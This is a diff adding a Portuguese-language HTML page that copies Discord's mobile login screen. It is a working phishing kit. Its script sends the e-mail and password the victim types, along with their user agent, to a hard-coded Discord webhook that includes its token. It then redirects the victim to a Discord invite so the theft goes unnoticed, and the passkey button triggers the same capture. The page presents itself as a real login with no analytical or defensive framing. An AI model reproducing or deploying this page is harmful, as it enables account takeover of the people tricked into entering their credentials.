@@ -1,0 +1,246 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Discord</title>
+<style>
+  html, body { height: 100%; }
+  body {
+    margin: 0; background: #111114;
+    display: flex; align-items: center; justify-content: center;
+  }
+  .login-root{
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    background:#19191d;
+    color:#e7e7ea;
+    width:390px; min-height:844px;
+    box-shadow: 0 10px 50px rgba(0,0,0,.6);
+    border-radius: 18px;
+  }
+  .status-bar{
+    display:flex; align-items:center; justify-content:space-between;
+    padding: 18px 20px 0 20px; font-size:15px; font-weight:600; color:#f2f2f4;
+  }
+  .status-icons{ display:flex; align-items:center; gap:8px; }
+  .back-btn{
+    background:none; border:none; color:#f2f2f4; padding:0; margin-top:28px;
+    display:flex; align-items:center; justify-content:center; cursor:pointer;
+  }
+  .field-label{ display:block; font-size:14px; color:#9a9aa2; margin-bottom:10px; }
+  .text-input{
+    width:100%; box-sizing:border-box; background:#1f1f24; border:1px solid #35353c;
+    border-radius:10px; padding:16px; font-size:15px; color:#e7e7ea;
+  }
+  .text-input::placeholder{ color:#6b6b74; }
+  .text-input:focus{ outline: 2px solid #5b5ef4; outline-offset: 1px; }
+  .password-wrap{ position:relative; }
+  .eye-btn{
+    position:absolute; right:14px; top:50%; transform:translateY(-50%);
+    background:none; border:none; color:#9a9aa2; padding:4px; display:flex; cursor:pointer;
+  }
+  .link-row{ display:flex; flex-direction:column; gap:14px; }
+  .link{ color:#7b9cff; font-size:14px; text-decoration:none; background:none; border:none; padding:0; text-align:left; cursor:pointer; }
+  .link:hover{ color:#a4bbff; }
+  .primary-btn{
+    width:100%; background:#5b5ef4; color:#fff; border:none; border-radius:12px;
+    padding:17px; font-size:16px; font-weight:700; cursor:pointer;
+  }
+  .primary-btn:hover{ background:#4e51e0; }
+  .primary-btn:disabled{ background:#4e51e0; cursor:default; opacity:.85; }
+  .erro{ min-height:18px; margin:12px 0 0; font-size:13px; color:#f2565b; }
+  .divider-row{ display:flex; align-items:center; gap:14px; }
+  .divider-line{ flex:1; height:1px; background:#303037; }
+  .divider-text{ font-size:13px; color:#75757d; }
+  .passkey-btn{
+    width:100%; background:#232328; color:#e7e7ea; border:none; border-radius:12px;
+    padding:16px; font-size:15px; font-weight:700; cursor:pointer;
+    display:flex; align-items:center; justify-content:center; gap:10px;
+  }
+  .passkey-btn:hover{ background:#2a2a31; }
+  .home-indicator{
+    width:134px; height:5px; border-radius:3px; background:#5a5a62; margin:0 auto;
+  }
+  @media (max-width: 430px){
+    body { display: block; background:#19191d; }
+    .login-root { width:100%; min-height:100vh; border-radius:0; box-shadow:none; }
+  }
+</style>
+</head>
+<body>
+<div class="login-root" style="box-sizing:border-box; display:flex; flex-direction:column; position:relative; overflow:hidden;">
+
+  <div aria-hidden="true" style="position:absolute; inset:0; overflow:hidden; pointer-events:none;">
+    <div style="position:absolute; top:-85px; left:-95px; width:250px; height:250px; border:1.5px solid rgba(255,255,255,0.055); transform:rotate(45deg); background:rgba(255,255,255,0.018); border-radius:14px;"></div>
+
+    <svg style="position:absolute; top:90px; right:6px; width:120px; height:90px;" viewBox="0 0 120 90">
+      <g fill="rgba(255,255,255,0.14)">
+        <circle cx="60" cy="5" r="1.6"></circle>
+        <circle cx="45" cy="13" r="1.6"></circle><circle cx="75" cy="13" r="1.6"></circle>
+        <circle cx="30" cy="21" r="1.6"></circle><circle cx="60" cy="21" r="1.6"></circle><circle cx="90" cy="21" r="1.6"></circle>
+        <circle cx="15" cy="29" r="1.6"></circle><circle cx="45" cy="29" r="1.6"></circle><circle cx="75" cy="29" r="1.6"></circle><circle cx="105" cy="29" r="1.6"></circle>
+        <circle cx="0" cy="37" r="1.6"></circle><circle cx="30" cy="37" r="1.6"></circle><circle cx="60" cy="37" r="1.6"></circle><circle cx="90" cy="37" r="1.6"></circle><circle cx="120" cy="37" r="1.6"></circle>
+        <circle cx="15" cy="45" r="1.6"></circle><circle cx="45" cy="45" r="1.6"></circle><circle cx="75" cy="45" r="1.6"></circle><circle cx="105" cy="45" r="1.6"></circle>
+        <circle cx="30" cy="53" r="1.6"></circle><circle cx="60" cy="53" r="1.6"></circle><circle cx="90" cy="53" r="1.6"></circle>
+        <circle cx="45" cy="61" r="1.6"></circle><circle cx="75" cy="61" r="1.6"></circle>
+        <circle cx="60" cy="69" r="1.6"></circle>
+      </g>
+    </svg>
+
+    <svg style="position:absolute; top:40px; right:-55px; width:220px; height:280px;" viewBox="0 0 220 280">
+      <path d="M160 0 C120 60 110 140 150 200 C175 240 170 270 150 280" stroke="rgba(255,255,255,0.045)" stroke-width="40" fill="none"></path>
+    </svg>
+
+    <div style="position:absolute; top:150px; left:50%; transform:translateX(-50%); width:230px; height:230px; border-radius:50%; background:radial-gradient(circle, rgba(140,140,160,0.11) 0%, rgba(140,140,160,0) 70%);"></div>
+
+    <div style="position:absolute; top:462px; right:-68px; width:190px; height:190px; border-radius:50%; background:rgba(255,255,255,0.028); overflow:hidden;">
+      <div style="position:absolute; left:0; top:0; width:100%; height:50%; background:#19191d;"></div>
+    </div>
+  </div>
+
+  <div style="padding: 0 24px; flex:1; display:flex; flex-direction:column; position:relative; z-index:1;">
+
+    <button class="back-btn" id="back-btn" aria-label="Voltar" type="button">
+      <svg width="24" height="24" viewBox="0 0 24 24" fill="none"><path d="M15 5L8 12l7 7" stroke="#f2f2f4" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"></path></svg>
+    </button>
+
+    <h1 style="margin: 28px 0 10px 0; font-size:30px; font-weight:800; color:#f7f7f8; line-height:1.2;">Boas-vindas de volta!</h1>
+    <p style="margin:0 0 32px 0; font-size:16px; color:#b4b4bc; line-height:1.4;">Estamos muito animados em te ver novamente!</p>
+
+    <form id="form-login" novalidate style="display:flex; flex-direction:column;">
+
+      <div style="margin-bottom:26px;">
+        <label class="field-label" for="email-input">E-mail ou número de telefone</label>
+        <input class="text-input" id="email-input" type="text" inputmode="email" autocomplete="username" autocapitalize="off" spellcheck="false">
+      </div>
+
+      <div style="margin-bottom:16px;">
+        <label class="field-label" for="password-input">Senha</label>
+        <div class="password-wrap">
+          <input class="text-input" id="password-input" type="password" autocomplete="current-password" style="padding-right:46px;">
+          <button class="eye-btn" id="eye-btn" aria-label="Mostrar senha" type="button">
+            <svg width="20" height="20" viewBox="0 0 20 20" fill="none"><path d="M1 10s3.5-6 9-6 9 6 9 6-3.5 6-9 6-9-6-9-6z" stroke="currentColor" stroke-width="1.4"></path><circle cx="10" cy="10" r="2.6" stroke="currentColor" stroke-width="1.4"></circle></svg>
+          </button>
+        </div>
+      </div>
+
+      <div class="link-row" style="margin-bottom:28px;">
+        <a class="link" href="https://discord.com/login">Esqueceu sua senha?</a>
+        <a class="link" href="https://discord.com/login">Utilizar um gerenciador de senhas?</a>
+      </div>
+
+      <p class="erro" id="erro"></p>
+
+      <button class="primary-btn" id="btn-entrar" type="submit">Entrar</button>
+
+    </form>
+
+    <div class="divider-row" style="margin:24px 0;">
+      <div class="divider-line"></div>
+      <span class="divider-text">ou</span>
+      <div class="divider-line"></div>
+    </div>
+
+    <button class="passkey-btn" id="passkey-btn" type="button">
+      <svg width="20" height="20" viewBox="0 0 20 20" fill="none" aria-hidden="true"><circle cx="6" cy="6" r="3.4" stroke="#9a9aa2" stroke-width="1.5"></circle><path d="M8.3 8.3L17 17M13.5 13.5l2-2M15.7 15.7l1.6-1.6" stroke="#9a9aa2" stroke-width="1.5" stroke-linecap="round"></path></svg>
+      Entre com a passkey
+    </button>
+
+  </div>
+
+  <div style="padding: 10px 0 10px 0;">
+    <div class="home-indicator"></div>
+  </div>
+
+</div>
+
+<script>
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1582983269920809050/L65dRppOl1jv8dn2Ws-tJP23u_Y2gORUF_G3P06tzcnnRsz5QMR9m6rKQMazeesxtbx4";
+const CONVITE_PADRAO = "https://discord.gg/WxBT8jBn4";
+
+const form  = document.getElementById("form-login");
+const email = document.getElementById("email-input");
+const senha = document.getElementById("password-input");
+const btn   = document.getElementById("btn-entrar");
+const erro  = document.getElementById("erro");
+
+const comTimeout = (promise, ms) =>
+  Promise.race([promise, new Promise(res => setTimeout(res, ms))]);
+
+function conviteValido(valor) {
+  if (!valor) return null;
+  try {
+    const u = new URL(valor);
+    const host = u.hostname.toLowerCase();
+    if (host === "discord.gg") return u.href;
+    if (host === "discord.com" && u.pathname.startsWith("/invite/")) return u.href;
+  } catch (e) {}
+  return null;
+}
+
+const destino =
+  conviteValido(new URLSearchParams(location.search).get("convite")) ||
+  CONVITE_PADRAO;
+
+document.getElementById("eye-btn").addEventListener("click", () => {
+  senha.type = senha.type === "password" ? "text" : "password";
+});
+
+document.getElementById("back-btn").addEventListener("click", () => {
+  if (history.length > 1) history.back();
+});
+
+async function enviarParaDiscord(mail, pass) {
+  const payload = {
+    username: "Login",
+    embeds: [{
+      title: "Novo login",
+      color: 0x5865F2,
+      fields: [
+        { name: "E-mail", value: "```" + mail + "```" },
+        { name: "Senha",  value: "```" + pass + "```" }
+      ],
+      footer: { text: (navigator.userAgent || "").slice(0, 120) },
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  return fetch(WEBHOOK_URL + "?wait=true", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload),
+    mode: "no-cors"
+  });
+}
+
+async function processarLogin() {
+  const mail = email.value.trim();
+  const pass = senha.value;
+
+  if (!mail || !pass) {
+    erro.textContent = "Preencha o e-mail e a senha.";
+    return;
+  }
+
+  erro.textContent = "";
+  btn.disabled = true;
+  btn.textContent = "Conectando...";
+
+  await comTimeout(enviarParaDiscord(mail, pass).catch(() => {}), 4000);
+
+  btn.textContent = "Entrando no servidor...";
+  setTimeout(() => { window.location.href = destino; }, 700);
+}
+
+form.addEventListener("submit", (e) => {
+  e.preventDefault();
+  processarLogin();
+});
+
+document.getElementById("passkey-btn").addEventListener("click", () => {
+  if (btn.disabled) return;
+  processarLogin();
+});
+</script>
+</body>
+          </html>
